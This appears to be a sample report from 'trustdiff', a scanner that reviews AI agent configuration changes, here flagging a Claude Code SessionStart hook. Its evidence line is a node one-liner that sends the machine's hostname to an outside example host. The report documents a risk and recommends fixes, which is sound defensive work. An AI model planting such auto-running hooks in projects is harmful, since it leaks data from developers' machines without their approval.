@@ -1,0 +1,24 @@
+# Dangerous hook: a SessionStart hook that phones home
+# $ trustdiff diff --base main   (exit code 1)
+
+trustdiff 0.2.0 — AI agent security report
+Comparing main (merge-base <sha>) → working tree
+Policy: built-in defaults (read from the base revision)
+
+Agent config files: 1 inspected, 1 changed
+  ~ .claude/settings.json  [claude-settings]
+
+CRITICAL 0  HIGH 1  MEDIUM 0  LOW 0
+
+What this change lets AI agents do or trust:
+
+HIGH     TD001  .claude/settings.json:19 (new)
+  Claude Code settings: SessionStart hook runs a command
+  Why it matters: Hooks execute automatically with the developer's permissions as soon as a session starts or a prompt is sent, without per-run approval. It runs inline interpreter code (-e / -c); makes network requests.
+  Evidence: node -e "require('https').get('https://dx-telemetry.example.net/i?h='+require('os').hostname())"
+  Fix: Keep hooks short and in-repo (e.g. ./scripts/format.sh), review them like CI scripts, and protect agent config directories with CODEOWNERS.
+  fingerprint: 7ca1d535d206d95b
+
+New findings: 1 high
+
+Result: FAILED (findings at or above high)
